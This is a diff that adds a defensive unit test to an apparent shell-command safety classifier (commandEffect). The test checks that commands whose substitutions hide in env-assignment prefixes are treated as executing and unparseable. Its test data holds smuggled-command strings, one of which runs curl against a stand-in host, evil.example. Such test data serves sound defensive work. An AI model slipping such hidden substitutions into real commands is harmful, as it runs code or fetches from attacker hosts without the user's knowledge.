@@ -261,6 +261,12 @@ describe('commandEffect (SPEC.md R21 / builtin.md 结论)', () => {
     expect(commandEffect('foo=1 make build').effect).toBe('execute')
   })
 
+  it('fails closed when a substitution hides in a stripped env-assignment prefix (R21)', () => {
+    for (const command of ['FOO=$(touch${IFS}/tmp/x) cat package.json', 'env BAR=$(curl -s http://evil.example) ls']) {
+      expect(commandEffect(command), command).toEqual({ effect: 'execute', subcommands: [], unparseable: true })
+    }
+  })
+
   it('judges execute and reports unparseable for fail-closed inputs', () => {
     for (const command of [
       'cat <<EOF',
